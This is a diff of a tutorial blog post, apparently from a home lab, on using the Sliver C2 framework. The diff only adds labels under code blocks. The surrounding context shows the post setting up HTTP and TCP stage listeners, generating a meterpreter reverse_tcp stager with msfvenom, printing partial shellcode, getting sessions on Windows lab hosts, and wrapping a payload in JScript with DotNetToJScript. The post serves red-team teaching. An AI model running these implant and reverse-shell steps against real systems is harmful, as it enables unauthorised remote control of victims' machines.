@@ -42,6 +42,7 @@ I had the best luck by installing using the kali repo.
 ```text
 sudo apt install sliver
 ```
+{: data-label="Terminal transcript" }
 
 For the sake of future reference - the sliver version installed is `1.5.42 - kali`.
 
@@ -70,6 +71,7 @@ Lets setup a profile, for a HTTP stager (`--http`) specifying our Kali system (1
 
 [*] Saved new implant profile demo
 ```
+{: data-label="Console transcript" }
 
 ### HTTP Listener Setup {#http-listener-setup}
 
@@ -82,6 +84,7 @@ Think of a listener as the equivalent of a metasploit Payload handler.  It liste
 ```text
 [*] Meterpreter session 98 opened (192.168.5.25:8999 -> 192.168.202.11:50037) at 2024-10-07 12:18:49 -0700
 ```
+{: data-label="Console output" }
 
 Going back to sliver, the HTTP listener is the protocol which will be used for the **long term** communication between the implant and the sliver server.  There are listeners for HTTP, HTTPS, mTLS, DNS, and Wireguard (`wg`).
 
@@ -95,6 +98,7 @@ Run the following command, specifying a local IP Address/Interface (`-L`), and a
 [*] Starting HTTP :8999 listener ...
 [*] Successfully started job #5
 ```
+{: data-label="Console transcript" }
 
 ### Stage Listener Setup {#stage-listener-setup}
 
@@ -105,6 +109,7 @@ The stage listener is used solely to deliver the "stage" or initial payload used
 ```text
 [*] Started HTTPS reverse handler on https://192.168.5.25:8999
 ```
+{: data-label="Console output" }
 
 #### Stage Listener Setup {#stage-listener-setup-1}
 
@@ -117,6 +122,7 @@ The command below shows us setting up a TCP stage listener on our Attacker IP In
 [*] Sliver name for profile demo: DISAPPOINTED_BLACKBOARD
 [*] Job 6 (tcp) started
 ```
+{: data-label="Console transcript" }
 
 ### Jerbs (aka `jobs`) {#jerbs-aka-jobs}
 
@@ -132,6 +138,7 @@ Not a 100% accurate meme, but staying with the South Park theme.  It's not a req
  5    http   tcp        8999
  6    TCP    tcp        9999   demo (Sliver name: DISAPPOINTED_BLACKBOARD)
 ```
+{: data-label="Console transcript" }
 
 ### Generate Stager {#generate-stager}
 
@@ -154,6 +161,7 @@ To continue with our stager, we'll generate a stager, on the local host and loca
 
 [*] Sliver implant stager saved to: /tmp/BAD_PURITAN
 ```
+{: data-label="Console transcript" }
 
 > A Note on Formats - If you run `help generate stager` or `generate stager -h` within sliver, you'll see the types of output formats.  For sliver 1.5.42, that's: `bash c csharp dw dword hex java js_be js_le num perl pl powershell ps1 py python raw rb ruby sh vbapplication vbscript`. These output formats map identically to `msfvenom`.
 
@@ -171,6 +179,7 @@ byte[] buf = new byte[511] {0xfc,0x48,0x83,0xe4,0xf0,0xe8,
 0x20,0x41,0xc1,0xc9,0x0d,0x41,0x01,0xc1,0xe2,0xed,0x52,0x41,
 < Truncated for Brevity>
 ```
+{: data-label="Terminal transcript" }
 
 <iframe allowfullscreen="" loading="lazy" src="https://tenor.com/embed/3013337251708911771" style="display:block;margin:1rem auto;width:100%;max-width:480px;aspect-ratio:1.000000;border:0" title="Tenor animation"></iframe>
 
@@ -191,6 +200,7 @@ INFO[2024-10-07T15:49:21-07:00] [sliver/server/msf/msf.go:208] /usr/bin/msfvenom
 INFO[2024-10-07T15:49:21-07:00] [github.com/grpc-ecosystem/go-grpc-middleware@v1.4.0/logging/logrus/options.go:220] finished unary call with code OK
 INFO[2024-10-07T15:49:45-07:00] [github.com/grpc-ecosystem/go-grpc-middleware@v1.4.0/logging/logrus/options.go:220] finished unary call with code OK
 ```
+{: data-label="Terminal transcript" }
 
 The noticeable command that stands out is `msfvenom` command which is run and using the same variables we specified in our `generate stager` command : `/usr/bin/msfvenom --platform windows --arch x64 --format csharp --payload windows/x64/meterpreter/reverse_tcp LHOST=192.168.5.25 LPORT=9999 EXITFUNC=thread` .
 
@@ -233,12 +243,14 @@ Ethernet adapter Ethernet0:
 
 C:\Users\student>sliverrev.exe
 ```
+{: data-label="Windows transcript" }
 
 Then check back within `sliver`. A notification should appear similar to below.  Remember that `DISAPPOINTED_BLACKBOARD` was the auto generated name of our `stage-listener` output.  Sliver also provides a random string value for the specific session (`c2bab9de`), we'll use that in a bit.:
 
 ```text
 [*] Session c2bab9de DISAPPOINTED_BLACKBOARD - 192.168.202.11:51027 (victim) - windows/amd64 - Mon, 07 Oct 2024 17:02:41 PDT
 ```
+{: data-label="Console output" }
 
 Interact with the session to validate the host info.
 
@@ -258,6 +270,7 @@ Interact with the session to validate the host info.
 +-------------------------------------------+
 1 adapters not shown.
 ```
+{: data-label="Console transcript" }
 
 ### JScript {#jscript}
 
@@ -270,12 +283,14 @@ Copy the `DotNetToJScript.exe`, `NDesk.Options.dll` and the `TestClass.dll` to t
 ```text
 DotNetToJScript.exe ExampleAssembly512.dll -c TestClass --lang=Jscript -ver=v4 -o slivrunner.js
 ```
+{: data-label="Windows command" }
 
 The `-ver=v4` specifies .NET version 4.0, and Jscript output (`--lang=Jscript`).  You should then be able to double click on the `slivrunner.js` file.  Going back to `sliver`, we'll see a connection.
 
 ```text
 [*] Session b5fd96eb DISAPPOINTED_BLACKBOARD - 192.168.202.12:51403 (Development) - windows/amd64 - Mon, 07 Oct 2024 17:28:22 PDT
 ```
+{: data-label="Console output" }
 
 ## Conclusion {#conclusion}
 
